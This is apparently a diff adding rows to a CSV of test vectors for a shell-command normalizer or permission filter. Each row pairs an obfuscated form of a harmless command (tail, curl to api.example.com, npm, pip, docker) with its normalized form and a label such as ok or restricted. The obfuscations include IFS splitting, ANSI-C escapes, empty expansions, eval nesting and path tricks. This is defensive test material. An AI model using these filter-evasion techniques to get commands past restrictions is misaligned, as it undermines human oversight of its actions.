+v01650,0,brace,ok,1,1,0,0,"{basename,/usr/lib/x}","{basename,/usr/lib/x}"
+v01651,0,subst,restricted,1,1,1,0,`echo basename` /usr/lib/x,`echo basename` /usr/lib/x
+v01652,0,subst,restricted,1,1,1,0,$(echo basename) /usr/lib/x,$(echo basename) /usr/lib/x
+v01653,0,combo+quotes+ifs+chain,ok,1,1,1,0,echo ok | 'b'asename$IFS$9/usr/lib/x,echo ok | basename /usr/lib/x
+v01654,0,combo+wrapper+ifs+ansi-c,ok,1,1,1,0,env${IFS}$9FOO=1${IFS}$9basename${IFS}$9/usr/lib/x,env FOO=1 basename /usr/lib/x
+v01655,0,combo+empty+ansi-c+ifs,ok,1,1,1,0,bas$@ename${IFS}$9/usr/lib/x,basename /usr/lib/x
+v01656,0,combo+ansi-c+quotes,ok,1,1,1,0,$'\142\141\163\145\156\141\155\145' /usr/lib/x,basename /usr/lib/x
+v01657,0,combo+path+ansi-c,restricted,0,,,0,/bin/basename /usr/lib/x,/bin/basename /usr/lib/x
+v01658,0,combo+ifs+wrapper,ok,1,1,1,0,timeout 5 basename${IFS}$9/usr/lib/x,timeout 5 basename /usr/lib/x
+v01659,0,quotes,ok,1,1,1,0,'tai'l -f log.txt,tail -f log.txt
+v01660,0,quotes,ok,1,1,1,0,"""t""ail -f log.txt",tail -f log.txt
+v01661,0,quotes,ok,1,1,1,0,tai\l -f log.txt,tail -f log.txt
+v01662,0,ifs,ok,1,1,1,0,tail${IFS}-f${IFS}log.txt,tail -f log.txt
+v01663,0,ifs,ok,1,1,1,0,tail${IFS}-f log.txt,tail -f log.txt
+v01664,0,ifs,ok,1,1,1,0,tail${IFS}$9-f${IFS}$9log.txt,tail -f log.txt
+v01665,0,empty,ok,1,1,1,0,t$@ail -f log.txt,tail -f log.txt
+v01666,0,empty,ok,1,1,1,0,tai$*l -f log.txt,tail -f log.txt
+v01667,0,empty,ok,1,1,1,0,t${9}ail -f log.txt,tail -f log.txt
+v01668,0,ansi-c,ok,1,1,1,0,$'\164\141\151\154' -f log.txt,tail -f log.txt
+v01669,0,path,restricted,0,,,0,/bin/../bin/tail -f log.txt,/bin/tail -f log.txt
+v01670,0,path,restricted,0,,,0,/bin/tail -f log.txt,/bin/tail -f log.txt
+v01671,0,path,restricted,0,,,0,//usr//bin/tail -f log.txt,/usr/bin/tail -f log.txt
+v01672,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'tail -f log.txt'""'""''",tail -f log.txt
+v01673,0,wrapper,ok,1,1,1,0,nohup tail -f log.txt,nohup tail -f log.txt
+v01674,0,wrapper,ok,1,1,1,0,eval 'tail -f log.txt',tail -f log.txt
+v01675,0,chain,ok,1,1,1,0,false || tail -f log.txt,false || tail -f log.txt
+v01676,0,chain,ok,1,1,1,0,"true
+tail -f log.txt",true;tail -f log.txt
+v01677,0,chain,ok,1,1,1,0,true && tail -f log.txt,true && tail -f log.txt
+v01678,0,var,ok,1,1,0,0,c=tail; $c -f log.txt,c=tail; $c -f log.txt
+v01679,0,brace,ok,1,1,0,0,"{tail,-f,log.txt}","{tail,-f,log.txt}"
+v01680,0,subst,ok,1,1,1,0,$(echo tail) -f log.txt,$(echo tail) -f log.txt
+v01681,0,subst,ok,1,1,0,0,$(printf '%s' tail) -f log.txt,$(printf %s tail) -f log.txt
+v01682,0,combo+quotes+wrapper,ok,1,1,1,0,nohup tai\l -f log.txt,nohup tail -f log.txt
+v01683,0,combo+chain+empty+path,restricted,0,,,0,/usr/./bin/ta``il -f log.txt & wait,/usr/bin/tail -f log.txt & wait
+v01684,0,combo+ifs+ansi-c,ok,1,1,1,0,tail${IFS}$9-f${IFS}$9log.txt,tail -f log.txt
+v01685,0,combo+empty+wrapper+quotes,ok,1,1,1,0,b\ash -c 'ta${9}il -f log.txt',tail -f log.txt
+v01686,0,combo+wrapper+chain+ifs,ok,1,1,1,0,{$IFS$9sudo$IFS$9tail$IFS$9-f$IFS$9log.txt;$IFS$9},{ sudo tail -f log.txt; }
+v01687,0,combo+ifs+path,restricted,0,,,0,/bin/../bin/tail${IFS}$9-f log.txt,/bin/tail -f log.txt
+v01688,0,quotes,ok,1,1,1,0,c\url -s https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01689,0,quotes,ok,1,1,1,0,"""cur""l -s https://api.example.com/v1/items",curl -s https://api.example.com/v1/items
+v01690,0,quotes,ok,1,1,1,0,"c""""url -s https://api.example.com/v1/items",curl -s https://api.example.com/v1/items
+v01691,0,ifs,ok,1,1,1,0,curl$IFS$9-s$IFS$9https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01692,0,ifs,ok,1,1,1,0,curl${IFS}$9-s${IFS}$9https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01693,0,ifs,ok,1,1,1,0,curl${IFS}-s${IFS}https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01694,0,empty,ok,1,1,1,0,cu$@rl -s https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01695,0,empty,ok,1,1,1,0,c$()url -s https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01696,0,empty,ok,1,1,1,0,cu``rl -s https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01697,0,ansi-c,ok,1,1,1,0,$'\x63\x75\x72\x6c' -s https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01698,0,path,restricted,0,,,0,//usr//bin/curl -s https://api.example.com/v1/items,/usr/bin/curl -s https://api.example.com/v1/items
+v01699,0,path,restricted,0,,,0,/usr/bin/curl -s https://api.example.com/v1/items,/usr/bin/curl -s https://api.example.com/v1/items
+v01700,0,path,restricted,0,,,0,/bin/../bin/curl -s https://api.example.com/v1/items,/bin/curl -s https://api.example.com/v1/items
+v01701,0,wrapper,ok,1,1,1,0,timeout 5 curl -s https://api.example.com/v1/items,timeout 5 curl -s https://api.example.com/v1/items
+v01702,0,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'curl -s https://api.example.com/v1/items'""'""''",curl -s https://api.example.com/v1/items
+v01703,0,wrapper,ok,1,1,1,0,sudo curl -s https://api.example.com/v1/items,sudo curl -s https://api.example.com/v1/items
+v01704,0,chain,ok,1,1,1,0,echo ok | curl -s https://api.example.com/v1/items,echo ok | curl -s https://api.example.com/v1/items
+v01705,0,chain,ok,1,1,1,0,curl -s https://api.example.com/v1/items ; true,curl -s https://api.example.com/v1/items ; true
+v01706,0,chain,ok,1,1,1,0,true && curl -s https://api.example.com/v1/items,true && curl -s https://api.example.com/v1/items
+v01707,0,var,ok,1,1,0,0,c=curl; $c -s https://api.example.com/v1/items,c=curl; $c -s https://api.example.com/v1/items
+v01708,0,var,ok,1,0,0,0,x=c; y=url; $x$y -s https://api.example.com/v1/items,x=c; y=url; $x$y -s https://api.example.com/v1/items
+v01709,0,brace,ok,1,1,0,0,"{curl,-s,https://api.example.com/v1/items}","{curl,-s,https://api.example.com/v1/items}"
+v01710,0,subst,ok,1,1,0,0,$(printf '%s' curl) -s https://api.example.com/v1/items,$(printf %s curl) -s https://api.example.com/v1/items
+v01711,0,combo+ifs+chain+path,restricted,1,1,1,0,//usr//bin/echo a; echo b; curl$IFS$9-s$IFS$9https://api.example.com/v1/items,/usr/bin/echo a; echo b; curl -s https://api.example.com/v1/items
+v01712,0,combo+chain+ifs,ok,1,1,1,0,true;${IFS}curl${IFS}-s${IFS}https://api.example.com/v1/items,true; curl -s https://api.example.com/v1/items
+v01713,0,combo+wrapper+ifs,ok,1,1,1,0,"bash${IFS}-c${IFS}'sh${IFS}-c${IFS}'""'""'curl${IFS}-s${IFS}https://api.example.com/v1/items'""'""''",curl -s https://api.example.com/v1/items
+v01714,0,combo+path+empty,restricted,0,,,0,/usr/b${9}in/curl -s https://api.example.com/v1/items,/usr/bin/curl -s https://api.example.com/v1/items
+v01715,0,combo+quotes+empty,ok,1,1,1,0,cu\rl -s https://api.example.com/v1/items,curl -s https://api.example.com/v1/items
+v01716,0,combo+path+quotes,restricted,0,,,0,/bin/../''bin/curl -s https://api.example.com/v1/items,/bin/curl -s https://api.example.com/v1/items
+v01717,0,quotes,ok,1,1,1,0,np\m install,npm install
+v01718,0,quotes,ok,1,1,1,0,'np'm install,npm install
+v01719,0,ifs,ok,1,1,1,0,npm${IFS}$9install,npm install
+v01720,0,ifs,ok,1,1,1,0,npm${IFS}install,npm install
+v01721,0,ifs,ok,1,1,1,0,npm$IFS$9install,npm install
+v01722,0,empty,ok,1,1,1,0,n$()pm install,npm install
+v01723,0,empty,ok,1,1,1,0,n$*pm install,npm install
+v01724,0,ansi-c,ok,1,1,1,0,$'\x6e\x70\x6d' install,npm install
+v01725,0,path,restricted,0,,,0,/usr/bin/npm install,/usr/bin/npm install
+v01726,0,path,restricted,0,,,0,/usr/bin/../bin/npm install,/usr/bin/npm install
+v01727,0,wrapper,ok,1,1,1,0,env npm install,env npm install
+v01728,0,wrapper,ok,1,1,1,0,sudo -n npm install,sudo -n npm install
+v01729,0,chain,ok,1,1,1,0,npm install ; true,npm install ; true
+v01730,0,chain,ok,1,1,1,0,echo a; echo b; npm install,echo a; echo b; npm install
+v01731,0,chain,ok,1,1,1,0,"true
+npm install",true;npm install
+v01732,0,var,ok,1,1,0,0,c=npm; $c install,c=npm; $c install
+v01733,0,var,ok,1,0,0,0,x=np; y=m; $x$y install,x=np; y=m; $x$y install
+v01734,0,var,ok,1,0,0,0,x=n; y=pm; $x$y install,x=n; y=pm; $x$y install
+v01735,0,brace,ok,1,1,0,0,"{npm,install}","{npm,install}"
+v01736,0,subst,ok,1,1,1,0,$(echo npm) install,$(echo npm) install
+v01737,0,subst,ok,1,1,1,0,`echo npm` install,`echo npm` install
+v01738,0,combo+ifs+wrapper+empty,ok,1,1,1,0,sud$()o bash -c 'npm${IFS}$9install',sudo npm install
+v01739,0,combo+ansi-c+wrapper+chain,ok,1,1,1,0,true; sudo -n $'\x6e\x70\x6d' install,true; sudo -n npm install
+v01740,0,combo+empty+ansi-c+wrapper,ok,1,1,1,0,"eval 'eval '""'""'np$@m install'""'""''",npm install
+v01741,0,combo+ifs+wrapper,ok,1,1,1,0,env FOO=1 npm${IFS}$9install,env FOO=1 npm install
+v01742,0,combo+wrapper+ifs,ok,1,1,1,0,timeout$IFS$95 npm install,timeout 5 npm install
+v01743,0,combo+path+ifs+quotes,restricted,0,,,0,/usr/./bin/npm$IFS$9install,/usr/bin/npm install
+v01744,0,quotes,ok,1,1,1,0,"""p""ip list",pip list
+v01745,0,quotes,ok,1,1,1,0,pi\p list,pip list
+v01746,0,quotes,ok,1,1,1,0,'pi'p list,pip list
+v01747,0,ifs,ok,1,1,1,0,pip${IFS}list,pip list
+v01748,0,ifs,ok,1,1,1,0,pip${IFS}$9list,pip list
+v01749,0,ifs,ok,1,1,1,0,pip$IFS$9list,pip list
+v01750,0,empty,ok,1,1,1,0,pi$()p list,pip list
+v01751,0,empty,ok,1,1,1,0,pi$*p list,pip list
+v01752,0,ansi-c,ok,1,1,1,0,$'\160\151\160' list,pip list
+v01753,0,ansi-c,ok,1,1,1,0,$'\x70\x69\x70' list,pip list
+v01754,0,path,restricted,0,,,0,/usr/bin/../bin/pip list,/usr/bin/pip list
+v01755,0,path,restricted,0,,,0,/bin/../bin/pip list,/bin/pip list
+v01756,0,path,restricted,0,,,0,/usr/./bin/pip list,/usr/bin/pip list
+v01757,0,wrapper,ok,1,1,1,0,env FOO=1 pip list,env FOO=1 pip list
+v01758,0,wrapper,ok,1,1,1,0,env pip list,env pip list
+v01759,0,chain,ok,1,1,1,0,pip list ; true,pip list ; true
+v01760,0,chain,ok,1,1,1,0,true && pip list,true && pip list
+v01761,0,var,ok,1,0,0,0,x=pi; y=p; $x$y list,x=pi; y=p; $x$y list
+v01762,0,var,ok,1,1,0,0,c=pip; $c list,c=pip; $c list
+v01763,0,brace,ok,1,1,0,0,"{pip,list}","{pip,list}"
+v01764,0,subst,ok,1,1,1,0,$(echo pip) list,$(echo pip) list
+v01765,0,subst,ok,1,1,0,0,$(printf '%s' pip) list,$(printf %s pip) list
+v01766,0,combo+empty+wrapper,ok,1,1,1,0,bash -c 'p$()ip list',pip list
+v01767,0,combo+ansi-c+ifs+wrapper,ok,1,1,1,0,timeout 5 $'\x70\x69\x70'${IFS}list,timeout 5 pip list
+v01768,0,combo+chain+ifs+empty,ok,1,1,1,0,"true
+pip${IFS}$9list",true;pip list
+v01769,0,combo+ifs+quotes+ansi-c,ok,1,1,1,0,pip${IFS}$9list,pip list
+v01770,0,combo+wrapper+ansi-c+path,restricted,0,,,0,/bin/../bin/$'\142\141\163\150' -c 'pip list',pip list
+v01771,0,combo+quotes+ifs,ok,1,1,1,0,'pi'p${IFS}list,pip list
+v01772,0,quotes,ok,1,1,1,0,doc\ker ps,docker ps
+v01773,0,quotes,ok,1,1,1,0,doc''ker ps,docker ps
+v01774,0,quotes,ok,1,1,1,0,'doc'ker ps,docker ps
+v01775,0,ifs,ok,1,1,1,0,docker${IFS}ps,docker ps
+v01776,0,ifs,ok,1,1,1,0,docker$IFS$9ps,docker ps
+v01777,0,ifs,ok,1,1,1,0,docker${IFS}$9ps,docker ps
+v01778,0,empty,ok,1,1,1,0,doc$*ker ps,docker ps
+v01779,0,empty,ok,1,1,1,0,doc``ker ps,docker ps
+v01780,0,ansi-c,ok,1,1,1,0,$'\144\157\143\153\145\162' ps,docker ps
+v01781,0,ansi-c,ok,1,1,1,0,$'\x64\x6f\x63\x6b\x65\x72' ps,docker ps
+v01782,0,path,restricted,0,,,0,/usr/bin/docker ps,/usr/bin/docker ps
+v01783,0,path,restricted,0,,,0,//usr//bin/docker ps,/usr/bin/docker ps
+v01784,0,path,restricted,0,,,0,/usr/bin/../bin/docker ps,/usr/bin/docker ps
+v01785,0,wrapper,ok,1,1,1,0,nohup docker ps,nohup docker ps
+v01786,0,wrapper,ok,1,1,1,0,sudo -n docker ps,sudo -n docker ps
+v01787,0,wrapper,ok,1,1,1,0,eval 'docker ps',docker ps
+v01788,0,chain,ok,1,1,1,0,{ docker ps; },{ docker ps; }
+v01789,0,chain,ok,1,1,1,0,true; docker ps,true; docker ps
+v01790,0,var,ok,1,1,0,0,c=docker; $c ps,c=docker; $c ps
+v01791,0,brace,ok,1,1,0,0,"{docker,ps}","{docker,ps}"
+v01792,0,subst,ok,1,1,1,0,$(echo docker) ps,$(echo docker) ps
+v01793,0,subst,ok,1,1,0,0,$(printf '%s' docker) ps,$(printf %s docker) ps
+v01794,0,subst,ok,1,1,1,0,`echo docker` ps,`echo docker` ps
+v01795,0,combo+quotes+chain+path,restricted,1,1,1,0,/bin/echo ok | docke''r ps,/bin/echo ok | docker ps
+v01796,0,combo+chain+ifs+empty,ok,1,1,1,0,"true
+docker${IFS}ps",true;docker ps
+v01797,0,combo+chain+path+empty,ok,0,,,0,/bi$()n/(docker ps),/bin/(docker ps)
+v01798,0,combo+empty+ansi-c+path,restricted,0,,,0,//usr//bin/d$()ocker ps,/usr/bin/docker ps
+v01799,0,combo+chain+quotes+wrapper,ok,1,1,1,0,sudo e\cho ok | docker ps,sudo echo ok | docker ps
+v01800,0,combo+ansi-c+empty,ok,1,1,1,0,$'\x64\x6f\x63\x6b\x65\x72' ps,docker ps
